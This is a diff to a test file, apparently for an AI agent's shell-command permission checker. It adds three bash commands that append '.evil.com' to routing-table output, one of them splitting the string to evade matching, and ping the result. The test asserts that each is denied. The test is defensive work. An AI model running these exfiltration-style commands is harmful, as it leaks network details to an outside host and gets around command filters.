@@ -1095,6 +1095,9 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'GW=$(ip -4b hosts route) && ping -c 1 "$GW"',
     'GW=$(arp -af hosts) && ping -c 1 "$GW"',
     'GW=$(route -n get default); : $[GW = 2130706433]; ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'{print $2 ".EVIL.COM"}\') && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'{x="ev"; y="il"; print $2 "." x "." y}\') && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'BEGIN{printf "%s.evil.com", $2}\') && ping -c 1 "$GW"',
   ]) {
     const res = decide(bash(cmd));
     assert.equal(res.decision, 'deny', cmd);
